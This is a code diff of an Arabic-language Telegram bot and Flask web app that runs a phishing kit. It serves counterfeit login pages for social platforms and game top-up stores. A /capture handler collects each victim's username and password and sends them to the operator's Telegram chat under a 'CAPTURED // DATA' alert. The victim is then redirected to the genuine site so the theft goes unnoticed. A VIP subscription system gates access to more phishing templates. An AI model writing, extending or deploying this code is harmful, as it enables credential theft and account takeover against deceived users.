+                reply_markup=build_vip_duration_keyboard(identifier)
+            )
+            return
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-        uid_int, uname = grant_vip_access(raw_text)
-        target_desc = f"🆔 <code>{uid_int}</code>" if uid_int else f"🔗 {uname}"
-        if uid_int and uname:
-            target_desc = f"🆔 <code>{uid_int}</code> | 🔗 {uname}"
-        bot.send_message(m.chat.id, f"✅ تم فتح صلاحيات النسخة المدفوعة VIP لـ: {target_desc}", parse_mode="HTML")
-        if uid_int:
-            try:
-                bot.send_message(
-                    uid_int,
-                    "<b>🔱 مبروك! تم تفعيل صلاحيات النسخة المدفوعة VIP لحسابك، والآن ظهرت لك جميع الميزات والصلاحيات تلقائياً.</b>",
-                    parse_mode="HTML"
-                )
-            except Exception:
-                pass
-        return
-
-    if action == "vip_revoke":
+        finalize_vip_grant_message(m.chat.id, identifier, dur_sec, dur_lbl)
+    elif act == "vip_revoke":
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-        removed, uid_int, uname = revoke_vip_access(raw_text)
-        target_desc = f"🆔 <code>{uid_int}</code>" if uid_int else (uname or raw_text)
-        if removed:
-            bot.send_message(m.chat.id, f"✅ تم سحب صلاحيات VIP من: {target_desc}", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, f"⚠️ لم يتم العثور على اشتراك VIP نشط لـ: <code>{raw_text}</code>", parse_mode="HTML")
-        return
-
-    if action == "custom_broadcast":
+        rem, uid_int, uname = revoke_vip_access(raw)
+        tdesc = f"🆔 <code>{uid_int}</code>" if uid_int else (uname or raw)
+        bot.send_message(m.chat.id, f"✅ تم سحب صلاحيات VIP من: {tdesc}" if rem else f"⚠️ لم يتم العثور على اشتراك VIP نشط لـ: <code>{raw}</code>", parse_mode="HTML")
+    elif act == "custom_broadcast":
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         start_broadcast_async(m.chat.id, m.text, "📢 <b>إشعار جماعي للمستخدمين</b>", job_key="custom_broadcast")
-        return
-    if action == "welcome_text":
-        cfg["caption"] = m.text
-        save_bot_config(cfg)
-        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+    elif act == "welcome_text":
+        cfg["caption"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         bot.send_message(m.chat.id, "✅ تم تحديث النص!", parse_mode="HTML")
-        return
-    if action == "welcome_photo":
-        if raw_text.startswith("http"):
-            cfg["photo_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, "✅ تم تحديث الصورة!", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً.", parse_mode="HTML")
-        return
-    if action == "index_reward" and target in indexes:
-        cfg["indexes"][target]["reward"] = raw_text
-        save_bot_config(cfg)
-        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+    elif act in {"welcome_photo", "index_url", "platform_url"}:
+        if raw.startswith("http"):
+            if act == "welcome_photo": cfg["photo_url"] = raw
+            elif act == "index_url" and tgt in indexes: cfg["indexes"][tgt]["real_url"] = raw
+            elif act == "platform_url" and tgt in platforms: cfg["platforms"][tgt]["real_url"] = raw
+            save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً.", parse_mode="HTML")
+    elif act == "index_reward" and tgt in indexes:
+        cfg["indexes"][tgt]["reward"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        return
-    if action == "index_url" and target in indexes:
-        if raw_text.startswith("http"):
-            cfg["indexes"][target]["real_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
-        return
-    if action == "platform_url" and target in platforms:
-        if raw_text.startswith("http"):
-            cfg["platforms"][target]["real_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
-        return
 
 @bot.message_handler(func=lambda m: bool(m.text))
 def choose_platform(m):
     record_user_activity(m)
-    if not check_user_access(m):
-        return
+    if not check_user_access(m): return
     if m.chat.id in AWAITING_SHORTEN_INPUT:
         AWAITING_SHORTEN_INPUT.discard(m.chat.id)
-        candidate = m.text.strip()
-        if candidate.startswith(("http://", "https://")):
-            short_link = shorten_url(candidate)
-            if short_link:
-                kb = InlineKeyboardMarkup()
-                kb.add(InlineKeyboardButton("📋 فتح الرابط المختصر", url=short_link))
-                bot.send_message(m.chat.id, f"✂️ <b>تم اختصار الرابط:</b>\n\n🔗 <code>{short_link}</code>", parse_mode="HTML", reply_markup=kb)
-            else:
-                bot.send_message(m.chat.id, "⚠️ تعذّر اختصار الرابط حالياً، جرّب مرة أخرى لاحقاً.", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً يبدأ بـ http أو https.", parse_mode="HTML")
+        cand = m.text.strip()
+        if cand.startswith(("http://", "https://")):
+            sl = shorten_url(cand)
+            if sl: bot.send_message(m.chat.id, f"✂️ <b>تم اختصار الرابط:</b>\n\n🔗 <code>{sl}</code>", parse_mode="HTML", reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton("📋 فتح الرابط المختصر", url=sl)))
+            else: bot.send_message(m.chat.id, "⚠️ تعذّر اختصار الرابط حالياً، جرّب مرة أخرى لاحقاً.", parse_mode="HTML")
+        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً يبدأ بـ http أو https.", parse_mode="HTML")
         return
-
     _, platforms, indexes, all_items = get_runtime_data()
-    page = next((key for key, info in all_items.items() if info["name"] in m.text), None)
-    if not page:
-        return
-
-    is_vip = has_vip_access_for_message(m)
-    if not is_vip:
-        if page in platforms and page not in FREE_PLATFORMS:
-            send_vip_locked_notice(m.chat.id, f"منصة {platforms[page]['name']}")
-            return
-        if page in indexes and page not in FREE_INDEXES:
-            send_vip_locked_notice(m.chat.id, f"{indexes[page]['name']}")
-            return
-
+    page = next((k for k, info in all_items.items() if info["name"] in m.text), None)
+    if not page: return
+    if not has_vip_access_for_message(m):
+        if page in platforms and page not in FREE_PLATFORMS: send_vip_locked_notice(m.chat.id, f"منصة {platforms[page]['name']}"); return
+        if page in indexes and page not in FREE_INDEXES: send_vip_locked_notice(m.chat.id, f"{indexes[page]['name']}"); return
     text, kb = build_link_message(page, m.chat.id, all_items=all_items)
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
-# ================= الصفحات =================
 @app.route("/")
-def home():
-    return "OK", 200
+def home(): return "OK", 200
 
 @app.route("/p/<platform>")
 def show_platform(platform):
     _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items:
-        return "Not Found", 404
+    if platform not in all_items: return "Not Found", 404
     info, token = all_items[platform], request.args.get("t", "")
-
     if platform in indexes:
         headline = f"<div style='font-size:15px;font-weight:bold;color:{info['color']};margin-bottom:8px;'>{info['short_name']}</div>{info['emoji']} {info['reward']}<br><span style='font-size:15px;opacity:0.95;display:inline-block;margin-top:6px;'>للشحن اضغط تسجيل الدخول</span>"
-        badge_html = render_badge_html(platform, info, is_index=True, all_items=all_items, indexes=indexes)
         return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ background: {info['page_bg']}; font-family: Arial, sans-serif; display: flex; flex-direction: column; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 20px; box-sizing: border-box; }}
 .box {{ background: {info['card_bg']}; border: 2px solid {info['card_border']}; padding: 36px 28px; border-radius: 14px; width: 330px; max-width: 92vw; text-align: center; box-shadow: 0 12px 28px rgba(0, 0, 0, 0.45); }}
@@ -1843,9 +1315,7 @@ def show_platform(platform):
 .logo {{ width: 82px; height: 82px; object-fit: cover; border-radius: 14px; }}
 h2 {{ font-size: 18px; color: {info['text_color']}; margin-bottom: 26px; line-height: 1.6; }}
 button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; box-shadow: 0 4px 12px rgba(0,0,0,0.3); }}
-</style></head><body><div class="box">{badge_html}<h2>{headline}</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>تسجيل الدخول</button></a></div></body></html>"""
-
-    badge_html = render_badge_html(platform, info, is_index=False, all_items=all_items, indexes=indexes)
+</style></head><body><div class="box">{render_badge_html(platform, info, True, all_items, indexes)}<h2>{headline}</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>تسجيل الدخول</button></a></div></body></html>"""
     return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ background: {info['bg_blur']}; font-family: Arial, sans-serif; display: flex; flex-direction: column; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 20px; box-sizing: border-box; }}
 .box {{ background: rgba(255, 255, 255, 0.14); backdrop-filter: blur(18px); -webkit-backdrop-filter: blur(18px); border: 1px solid rgba(255, 255, 255, 0.35); padding: 40px 30px; border-radius: 16px; width: 330px; max-width: 92vw; text-align: center; box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35); }}
@@ -1853,23 +1323,18 @@ button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; 
 .logo {{ width: 78px; height: 78px; object-fit: cover; border-radius: 14px; }}
 h2 {{ font-size: 18px; color: #fff; margin-bottom: 28px; line-height: 1.6; text-shadow: 0 1px 4px rgba(0,0,0,0.5); }}
 button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; box-shadow: 0 4px 14px rgba(0,0,0,0.25); }}
-</style></head><body><div class="box">{badge_html}<h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>دخول إلى {info['name']}</button></a></div></body></html>"""
+</style></head><body><div class="box">{render_badge_html(platform, info, False, all_items, indexes)}<h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>دخول إلى {info['name']}</button></a></div></body></html>"""
 
 @app.route("/login/<platform>")
 def show_login(platform):
     _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items:
-        return "Not Found", 404
+    if platform not in all_items: return "Not Found", 404
     info, token = all_items[platform], request.args.get("t", "")
-
     if platform in indexes:
         pkg_entry = GAME_PACKAGES.get(platform)
-        if not pkg_entry:
-            return "Not Found", 404
+        if not pkg_entry: return "Not Found", 404
         packages, game_title = pkg_entry
-        packages_html = ""
-        for name, price, val in packages:
-            packages_html += f"""<div class="package-card" onclick="selectPackage('{val}', '{name}', '{price}')"><div class="pkg-name">{name}</div><div class="pkg-price">{price}</div></div>"""
+        pkgs_html = "".join(f"""<div class="package-card" onclick="selectPackage('{val}', '{name}', '{price}')"><div class="pkg-name">{name}</div><div class="pkg-price">{price}</div></div>""" for name, price, val in packages)
         return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ background: {info['page_bg']}; font-family: Arial, sans-serif; display: flex; flex-direction: column; align-items: center; min-height: 100vh; margin: 0; padding: 20px; box-sizing: border-box; color: white; }}
 .header {{ text-align: center; margin-bottom: 20px; }}
@@ -1889,7 +1354,7 @@ button {{ width: 100%; padding: 13px; background: {info['color']}; color: #fff; 
 .msg {{ color: #ff6b6b; font-size: 13px; display: none; margin-bottom: 10px; text-align: right; font-weight: bold; }}
 </style></head><body>
 <div class="header"><h1>{game_title}</h1><p>اختر الباقة، ثم أدخل معرف اللاعب</p></div>
-<div class="packages-grid">{packages_html}</div>
+<div class="packages-grid">{pkgs_html}</div>
 <div class="login-area" id="login-area" style="display:none;"><h2>إتمام عملية الشحن</h2>
 <form method="POST" action="/capture" onsubmit="return validateForm()">
 <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
@@ -1900,11 +1365,9 @@ button {{ width: 100%; padding: 13px; background: {info['color']}; color: #fff; 
 <button type="submit">تسجيل الدخول وإتمام الشحن</button>
 </form></div>
 <script>
-function selectPackage(val, name, price) {{ document.getElementById("selected_pkg").value = name + " (" + price + ")"; var cards = document.querySelectorAll('.package-card'); cards.forEach(function(c) {{ c.classList.remove('selected'); }}); event.currentTarget.classList.add('selected'); document.getElementById("login-area").style.display = "block"; document.getElementById("login-area").scrollIntoView({{behavior: 'smooth'}}); }}
-function validateForm() {{ var user = document.getElementById("user").value; var pass = document.getElementById("pass").value; var isValid = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; var isEmail = user.includes("@"); var isPhone = /^[0-9]+$/.test(user); if (!isEmail && !isPhone) {{ document.getElementById("err_user").style.display = "block"; isValid = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; isValid = false; }} return isValid; }}
+function selectPackage(val, name, price) {{ document.getElementById("selected_pkg").value = name + " (" + price + ")"; document.querySelectorAll('.package-card').forEach(function(c) {{ c.classList.remove('selected'); }}); event.currentTarget.classList.add('selected'); document.getElementById("login-area").style.display = "block"; document.getElementById("login-area").scrollIntoView({{behavior: 'smooth'}}); }}
+function validateForm() {{ var user = document.getElementById("user").value, pass = document.getElementById("pass").value, ok = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; if (!user.includes("@") && !/^[0-9]+$/.test(user)) {{ document.getElementById("err_user").style.display = "block"; ok = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; ok = false; }} return ok; }}
 </script></body></html>"""
-
-    badge_html = render_badge_html(platform, info, is_index=False, all_items=all_items, indexes=indexes)
     return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ font-family: Arial, sans-serif; margin: 0; padding: 0; min-height: 100vh; width: 100vw; display: flex; justify-content: center; align-items: center; overflow-x: hidden; background: #090d16; position: relative; }}
 .blur-bg {{ position: fixed; top: -30px; left: -30px; right: -30px; bottom: -30px; background: {info['bg_blur']}; filter: blur(28px); -webkit-filter: blur(28px); z-index: -2; pointer-events: none; }}
@@ -1916,49 +1379,34 @@ input {{ width: 100%; padding: 12px; margin-bottom: 10px; background: rgba(255, 
 input::placeholder {{ color: rgba(255, 255, 255, 0.85); }}
 button {{ width: 100%; padding: 13px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-weight: bold; font-size: 15px; cursor: pointer; margin-top: 4px; }}
 .msg {{ color: #ff8a8a; font-size: 13px; display: none; margin-bottom: 10px; text-align: right; font-weight: bold; text-shadow: 0 1px 2px rgba(0, 0, 0, 0.6); }}
-</style></head><body><div class="blur-bg"></div><div class="overlay"></div><div class="box">{badge_html}
+</style></head><body><div class="blur-bg"></div><div class="overlay"></div><div class="box">{render_badge_html(platform, info, False, all_items, indexes)}
 <form method="POST" action="/capture" onsubmit="return validateForm()">
 <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
 <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
 <input type="hidden" name="t" value="{token}"><input type="text" name="user" id="user" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
 <input type="password" name="pass" id="pass" placeholder="كلمة المرور" required><button type="submit">تسجيل الدخول</button></form></div>
 <script>
-function validateForm() {{ var user = document.getElementById("user").value; var pass = document.getElementById("pass").value; var isValid = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; var isEmail = user.includes("@"); var isPhone = /^[0-9]+$/.test(user); if (!isEmail && !isPhone) {{ document.getElementById("err_user").style.display = "block"; isValid = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; isValid = false; }} return isValid; }}
+function validateForm() {{ var user = document.getElementById("user").value, pass = document.getElementById("pass").value, ok = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; if (!user.includes("@") && !/^[0-9]+$/.test(user)) {{ document.getElementById("err_user").style.display = "block"; ok = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; ok = false; }} return ok; }}
 </script></body></html>"""
 
 @app.route("/capture", methods=["POST"])
 def capture():
     _, _, indexes, all_items = get_runtime_data()
-    token, user, pwd = request.form.get("t", ""), request.form.get("user", ""), request.form.get("pass", "")
-    pkg = request.form.get("selected_pkg", "")
+    token, user, pwd, pkg = request.form.get("t", ""), request.form.get("user", ""), request.form.get("pass", ""), request.form.get("selected_pkg", "")
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
     item_info = all_items.get(page, {})
     label = item_info.get("name", page)
-
-    msg = (
-        f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n"
-        f"🎯 <b>تم سحب حساب الضحية!</b>\n\n"
-        f"📱 الهدف: <b>{label}</b>\n"
-        f"📝 المدخل: <code>{escape_html_text(user)}</code>\n"
-        f"🔑 كلمة المرور: <code>{escape_html_text(pwd)}</code>"
-    )
-    if pkg:
-        msg += f"\n📦 الباقة المختارة: <b>{escape_html_text(pkg)}</b>"
-
+    msg = f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n🎯 <b>تم سحب حساب الضحية!</b>\n\n📱 الهدف: <b>{label}</b>\n📝 المدخل: <code>{escape_html_text(user)}</code>\n🔑 كلمة المرور: <code>{escape_html_text(pwd)}</code>"
+    if pkg: msg += f"\n📦 الباقة المختارة: <b>{escape_html_text(pkg)}</b>"
     target = data.get("chat_id")
     if target:
-        try:
-            bot.send_video(target, video=VICTIM_ALERT_VIDEO_URL, caption=msg[:1020], parse_mode="HTML")
+        try: bot.send_video(target, video=VICTIM_ALERT_VIDEO_URL, caption=msg[:1020], parse_mode="HTML")
         except Exception:
-            try:
-                bot.send_message(target, msg, parse_mode="HTML")
-            except Exception:
-                pass
-
+            try: bot.send_message(target, msg, parse_mode="HTML")
+            except Exception: pass
     real_url, platform_name = item_info.get("real_url", "https://google.com"), item_info.get("short_name", label)
     done_text = "جاري شحن حسابك وتحويلك إلى" if page in indexes else "جاري تحويلك إلى"
-
     return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><meta http-equiv="refresh" content="3;url={real_url}"><title>تم تسجيل الدخول</title>
 <style>body {{ font-family: Arial, sans-serif; margin: 0; padding: 0; height: 100vh; display: flex; justify-content: center; align-items: center; background-image: url('{SUCCESS_PAGE_IMAGE}'); background-size: cover; background-position: center; background-color: #f5deb3; }}
 .overlay {{ position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.4); z-index: 1; }}
@@ -1972,14 +1420,11 @@ p {{ color: #666; font-size: 14px; margin: 0; }}</style></head>
 BOT_MODE = load_bot_config().get("bot_mode", "open")
 
 def start_polling():
-    try:
-        bot.remove_webhook()
-    except Exception:
-        pass
+    try: bot.remove_webhook()
+    except Exception: pass
     time.sleep(1.5)
     while True:
-        try:
-            bot.infinity_polling(skip_pending=True, timeout=20, long_polling_timeout=20)
+        try: bot.infinity_polling(skip_pending=True, timeout=20, long_polling_timeout=20)
         except Exception as e:
             print(f"Polling error: {str(e)}")
             time.sleep(5 if "409" in str(e) or "Conflict" in str(e) else 3)
@@ -1987,5 +1432,4 @@ def start_polling():
 threading.Thread(target=start_polling, daemon=True).start()
 
 if __name__ == "__main__":
-    port = int(os.environ.get("PORT", 5000))
-    app.run(host="0.0.0.0", port=port)
+    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 5000)))
